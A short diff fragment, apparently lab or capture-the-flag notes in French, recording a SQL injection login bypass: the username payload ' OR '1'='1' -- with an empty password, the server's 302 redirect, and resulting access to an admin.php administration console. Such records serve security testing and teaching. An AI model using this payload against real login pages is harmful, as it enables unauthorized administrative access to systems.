@@ -1,0 +1,5 @@
+payload username:  ' OR '1'='1' --    (mot de passe vide)
+HTTP/1.1 302 Found
+Location: index.php
+-> acces admin.php :
+Console d'administration
